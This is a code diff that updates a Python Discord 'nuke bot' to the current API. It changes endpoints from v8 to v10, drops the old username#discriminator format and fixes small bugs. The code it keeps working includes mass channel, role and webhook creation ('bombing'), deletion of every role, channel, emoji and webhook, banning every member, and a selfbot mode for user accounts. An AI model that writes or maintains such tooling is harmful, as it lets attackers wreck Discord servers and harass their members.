@@ -252,38 +252,8 @@ updateVerbose()
 #         return None
 #     return {protocol: choice(proxies)}
 
-is_selfbot = True
+is_selfbot = False
 headers = {}
-
-def checkToken(token=None):
-    if token is None:
-        token = settings.get('token')
-
-    global is_selfbot, headers
-    if not token:
-        print('Missing Discord bot token.')
-        sys.exit(1)
-
-    headers = {
-        'Authorization': f'Bot {token}',
-        'Content-Type': 'application/json',
-    }
-    is_selfbot = False
-    try:
-        headers = {'authorization': token, 'content-type': 'application/json'}
-        print('Checking selfbot token.', end='\r')
-        headers['authorization'] = 'Bot ' + token
-        print('Checking normal bot token.', end='\r')
-        if not 'id' in requests.get(url='https://discord.com/api/v8/users/@me', timeout=timeout, headers=headers).json():
-            print('Invalid token is being used.')
-            exit()
-
-    except requests.exceptions.ConnectionError:
-        print('You should probably consider connecting to the internet before using any discord related stuff. If you are connected to wifi and still seeing this message, then maybe try turn off your VPN/proxy/TOR node. If you are still seeing this message or you just don\'t what to turn off vpn, you can try to use websites like repl/heroku/google cloud to host the bot for you. The source code is on https://github.com/TKperson/Nuking-Discord-Server-Bot-Nuke-Bot.')
-        exit()
-    except (requests.exceptions.InvalidHeader, json.decoder.JSONDecodeError):
-        print('Invalid token is being used.')
-        exit()
 
 def checkToken(token=None):
     """Validate a bot token using Discord's current REST API."""
@@ -356,7 +326,7 @@ client.remove_command('help')
 async def on_connect():
     if is_selfbot:
         for user in settings['permissions']:
-            if str(client.user.id) == user or f'{client.user.name}#{client.user.discriminator}' == user:
+            if str(client.user.id) == user or str(client.user) == user:
                 global selfbot_has_perm
                 selfbot_has_perm = True
                 settings['permissions'].append(str(client.user.id))
@@ -371,7 +341,7 @@ async def on_ready():
     print('/+========================================================')
     print(f'| | {Fore.GREEN}Bot ready.')
     print(f'| {Fore.MAGENTA}+ Logged in as')
-    print(f'| | {client.user.name}#{client.user.discriminator}')
+    print(f'| | {client.user}')
     print(f'| | {client.user.id}')
     print(f'| {Fore.MAGENTA}+ Permission given to ')
     for permission in settings['permissions']:
@@ -487,7 +457,7 @@ if is_selfbot:
     async def on_message(message):
         if message.content.startswith(settings["command_prefix"]) and checkPerm(await client.get_context(message)):
             if message.author.id == client.user.id and not selfbot_has_perm:
-                consoleLog(f'{Fore.YELLOW}Account owner {Fore.LIGHTBLUE_EX}"{client.user.name}#{client.user.discriminator}" {Fore.YELLOW}tried to use {Fore.LIGHTBLUE_EX}"{message.content}"{Fore.BLUE}. Too bad, he/she doesn\'t of the power to use this bot.', True)
+                consoleLog(f'{Fore.YELLOW}Account owner {Fore.LIGHTBLUE_EX}"{client.user}" {Fore.YELLOW}tried to use {Fore.LIGHTBLUE_EX}"{message.content}"{Fore.BLUE}. Too bad, he/she doesn\'t of the power to use this bot.', True)
                 return
 
             message.author = client.user
@@ -608,12 +578,12 @@ def checkPerm(ctx):
         return True
 
     for user in settings['permissions']:
-        if str(ctx.author.id) == user or f'{ctx.author.name}#{ctx.author.discriminator}' == user:
+        if str(ctx.author.id) == user or str(ctx.author) == user:
             return True
     if not isDM(ctx):
-        consoleLog(f'{Fore.LIGHTRED_EX}{ctx.author.name}#{ctx.author.discriminator} {Fore.RESET}tried to use {Fore.LIGHTYELLOW_EX}"{ctx.message.content}" {Fore.RESET}in server {Fore.LIGHTYELLOW_EX}"{ctx.guild.name}"{Fore.RESET}, at channel {Fore.LIGHTYELLOW_EX}"{ctx.channel.name}"{Fore.RESET}.', True)
+        consoleLog(f'{Fore.LIGHTRED_EX}{ctx.author} {Fore.RESET}tried to use {Fore.LIGHTYELLOW_EX}"{ctx.message.content}" {Fore.RESET}in server {Fore.LIGHTYELLOW_EX}"{ctx.guild.name}"{Fore.RESET}, at channel {Fore.LIGHTYELLOW_EX}"{ctx.channel.name}"{Fore.RESET}.', True)
     else:
-        consoleLog(f'{Fore.LIGHTRED_EX}{ctx.author.name}#{ctx.author.discriminator} {Fore.RESET}tried to use {Fore.LIGHTYELLOW_EX}"{ctx.message.content}" {Fore.RESET}in {Fore.LIGHTYELLOW_EX}the bot\'s direct message{Fore.RESET}.', True)
+        consoleLog(f'{Fore.LIGHTRED_EX}{ctx.author} {Fore.RESET}tried to use {Fore.LIGHTYELLOW_EX}"{ctx.message.content}" {Fore.RESET}in {Fore.LIGHTYELLOW_EX}the bot\'s direct message{Fore.RESET}.', True)
     return False
 
 def fixedChoice():
@@ -722,14 +692,14 @@ async def voiceChannels(ctx, n='1'):
     await embed(ctx, n, 'Voice channels', selected_server.voice_channels)
 
 @commands.check(checkPerm)
-@client.command(name='emojis', alises=['em', 'emoji'])
+@client.command(name='emojis', aliases=['em', 'emoji'])
 async def emojis(ctx, n='1'):
     if not await hasTarget(ctx):
         return
     await embed(ctx, n, 'Emojis', selected_server.emojis)
 
 @commands.check(checkPerm)
-@client.command(name='members', alises=['me', 'member'])
+@client.command(name='members', aliases=['me', 'member'])
 async def members(ctx, command='1', *, args=None):
     if not await hasTarget(ctx):
         return
@@ -741,7 +711,8 @@ async def members(ctx, command='1', *, args=None):
 async def bans(ctx, n='1'):
     if not await hasTarget(ctx):
         return
-    await embed(ctx, n, 'Bans', [s.user for s in await selected_server.bans()])
+    ban_entries = [entry async for entry in selected_server.bans()]
+    await embed(ctx, n, 'Bans', [entry.user for entry in ban_entries])
 
 @commands.check(checkPerm)
 @client.command(name='connect', aliases=['con'])
@@ -1017,9 +988,9 @@ async def ban(ctx, member_:discord.Member):
         return
     try:
         await member_.ban()
-        await log(ctx, f'Successfully banned `{member_.name}#{member_.discriminator}`.')
+        await log(ctx, f'Successfully banned `{member_}`.')
     except:
-        await log(ctx, f'Unable to ban `{member_.name}#{member_.discriminator}`.')
+        await log(ctx, f'Unable to ban `{member_}`.')
         raise
 
 @commands.check(checkPerm)
@@ -1034,9 +1005,9 @@ async def unban(ctx, *, name):
         return
     try:
         await selected_server.unban(member_)
-        await log(ctx, f'`{member_.name}#{member_.discriminator}` is now free :).')
+        await log(ctx, f'`{member_}` is now free :).')
     except:
-        await log(ctx, f'Failed to unban `{member_.name}#{member_.discriminator}`.')
+        await log(ctx, f'Failed to unban `{member_}`.')
         raise
 
 @commands.check(checkPerm)
@@ -1078,7 +1049,7 @@ async def disableCommunityMode(ctx):
 
     try:
         await log(ctx, f'{Fore.YELLOW}Disabling community mode')
-        r = requests.patch(f'https://discord.com/api/v8/guilds/{selected_server.id}', headers=headers, json=
+        r = requests.patch(f'https://discord.com/api/v10/guilds/{selected_server.id}', headers=headers, json=
         {'description': None, 'features': {'0': 'NEWS'},
          'preferred_locale': 'en-US',
          'public_updates_channel_id': None, 'rules_channel_id': None})
@@ -1185,7 +1156,7 @@ async def channelBomb(ctx, n, method='fixed'):
             'name': method(),
             'permission_overwrites': []
         }
-        q.put((requests.post, f'https://discord.com/api/v8/guilds/{selected_server.id}/channels', headers, payload))
+        q.put((requests.post, f'https://discord.com/api/v10/guilds/{selected_server.id}/channels', headers, payload))
 
     q.join()
     consoleLog('Done text channel bombing.', True)
@@ -1217,7 +1188,7 @@ async def categoryBomb(ctx, n, method):
             'name': method(),
             'permission_overwrites': []
         }
-        q.put((requests.post, f'https://discord.com/api/v8/guilds/{selected_server.id}/channels', headers, payload))
+        q.put((requests.post, f'https://discord.com/api/v10/guilds/{selected_server.id}/channels', headers, payload))
 
     q.join()
     consoleLog('Done category bombing.', True)
@@ -1247,7 +1218,7 @@ async def roleBomb(ctx, n, method):
         payload = {
             'name': method()
         }
-        q.put((requests.post, f'https://discord.com/api/v8/guilds/{selected_server.id}/roles', headers, payload))
+        q.put((requests.post, f'https://discord.com/api/v10/guilds/{selected_server.id}/roles', headers, payload))
 
     q.join()
     consoleLog('Done role bombing.', True)
@@ -1291,7 +1262,7 @@ async def webhook(ctx, *, args=None):
                 return
             for i in range(int(name)):
                 payload = {'name': random_b64(10)}
-                q.put((requests.post, f'https://discord.com/api/v8/channels/{channels.pop(randrange(len(channels))).id}/webhooks', headers, payload))
+                q.put((requests.post, f'https://discord.com/api/v10/channels/{channels.pop(randrange(len(channels))).id}/webhooks', headers, payload))
             q.join()
             await log(ctx, f'`{name}` webhooks has been created.')
         elif len(channels) == 1 and int(name) < 100000000:
@@ -1303,7 +1274,7 @@ async def webhook(ctx, *, args=None):
                     await log(ctx, f'Cannot find channel {channel}.')
                     continue
                 payload = {'name': random_b64(10)}
-                q.put((requests.post, f'https://discord.com/api/v8/channels/{checked_channel.id}/webhooks', headers, payload))
+                q.put((requests.post, f'https://discord.com/api/v10/channels/{checked_channel.id}/webhooks', headers, payload))
 
     elif args[0] == 'delete' or args[0] == 'remove':
         name = args[1]
@@ -1313,7 +1284,7 @@ async def webhook(ctx, *, args=None):
             await log(ctx, f'Unable to find webhook `{name}`.')
             return
 
-        requests.delete(f'https://discord.com/api/v8/webhooks/{webhook.id}', headers=headers)
+        requests.delete(f'https://discord.com/api/v10/webhooks/{webhook.id}', headers=headers)
         await log(ctx, f'Webhook `{webhook.name}` is removed from the server.')
 
     elif args[0] == 'attack':
@@ -1420,7 +1391,7 @@ async def deleteAllRoles(ctx):
 
     consoleLog(f'{Fore.YELLOW}Starting to delete all roles...', True)
     for role in selected_server.roles:
-        q.put((requests.delete, f'https://discord.com/api/v8/guilds/{selected_server.id}/roles/{role.id}', headers, None))
+        q.put((requests.delete, f'https://discord.com/api/v10/guilds/{selected_server.id}/roles/{role.id}', headers, None))
 
     q.join()
     consoleLog(f'{Fore.GREEN}Finished deleting roles.', True)
@@ -1433,7 +1404,7 @@ async def deleteAllChannels(ctx):
 
     consoleLog(f'{Fore.YELLOW}Starting to delete all types of channels...', True)
     for channel in selected_server.channels:
-        q.put((requests.delete, f'https://discord.com/api/v8/channels/{channel.id}', headers, None))
+        q.put((requests.delete, f'https://discord.com/api/v10/channels/{channel.id}', headers, None))
 
     q.join()
     consoleLog(f'{Fore.GREEN}Finished deleting channels.', True)
@@ -1446,7 +1417,7 @@ async def deleteAllEmojis(ctx):
 
     consoleLog(f'{Fore.YELLOW}Starting to delete all emojis...', True)
     for emote in selected_server.emojis:
-        q.put((requests.delete, f'https://discord.com/api/v8/guilds/{selected_server.id}/emojis/{emote.id}', headers, None))
+        q.put((requests.delete, f'https://discord.com/api/v10/guilds/{selected_server.id}/emojis/{emote.id}', headers, None))
 
     q.join()
     consoleLog(f'{Fore.GREEN}Finished deleting emojis.', True)
@@ -1459,7 +1430,7 @@ async def deleteAllWebhooks(ctx):
 
     consoleLog(f'{Fore.YELLOW}Starting to delete all webhooks...', True)
     for webhook in await selected_server.webhooks():
-        q.put((requests.delete, f'https://discord.com/api/v8/webhooks/{webhook.id}', headers, None))
+        q.put((requests.delete, f'https://discord.com/api/v10/webhooks/{webhook.id}', headers, None))
 
     q.join()
     consoleLog(f'{Fore.GREEN}Finished deleting webhooks.', True)
@@ -1473,10 +1444,10 @@ async def banAll(ctx):
     payload = {'delete_message_days':'0', 'reason': ''}
     consoleLog(f'{Fore.YELLOW}Starting ban all...', True)
     for member_ in selected_server.members:
-        if f'{member_.name}#{member_.discriminator}' in settings['ban_whitelist'] or str(member_.id) in settings['ban_whitelist']:
-            consoleLog(f'Ban skipped for {member_.name}#{member_.discriminator} -> in ban whitelist')
+        if str(member_) in settings['ban_whitelist'] or str(member_.id) in settings['ban_whitelist']:
+            consoleLog(f'Ban skipped for {member_} -> in ban whitelist')
             continue
-        q.put((requests.put, f'https://discord.com/api/v8/guilds/{selected_server.id}/bans/{member_.id}', headers, payload))
+        q.put((requests.put, f'https://discord.com/api/v10/guilds/{selected_server.id}/bans/{member_.id}', headers, payload))
 
     q.join()
     consoleLog(f'{Fore.GREEN}Ban all completed.', True)
@@ -2232,13 +2203,13 @@ async def purge(ctx, n=None):
         await log(ctx, 'Please enter a positive integer.')
         return
 
-    to_delete_messages = await ctx.channel.history(limit=n).flatten()
+    to_delete_messages = [message async for message in ctx.channel.history(limit=n)]
     consoleLog('Due to discord ratelimitings purging messages cannot be run in a fast pace. After every message the bot will timeout for 3 seconds', True)
     delay_time = 0
     for message in to_delete_messages:
         while True:
             await asyncio.sleep(delay_time)
-            r = requests.delete(f'https://discord.com/api/v8/channels/{ctx.channel.id}/messages/{message.id}', headers=headers)
+            r = requests.delete(f'https://discord.com/api/v10/channels/{ctx.channel.id}/messages/{message.id}', headers=headers)
             if r.status_code == 429:
                 delay_time = r.json()['retry_after']
                 consoleLog(f'ratelimiting reached. Purging delay has been set to -> {str(delay_time)} seconds')
@@ -2321,7 +2292,7 @@ async def autoNick(ctx):
         auto_nick = True
         while auto_nick:
             # payload = {'nick': ''.join(choice(alphanum) for _ in range(10))}
-            # q.put((requests.patch, f'https://discord.com/api/v8/guilds/{selected_server.id}/members/%40me/nick', headers, payload))
+            # q.put((requests.patch, f'https://discord.com/api/v10/guilds/{selected_server.id}/members/%40me/nick', headers, payload))
 
             await selected_server.me.edit(nick=''.join(choices(alphanum, k=10)))
     else:
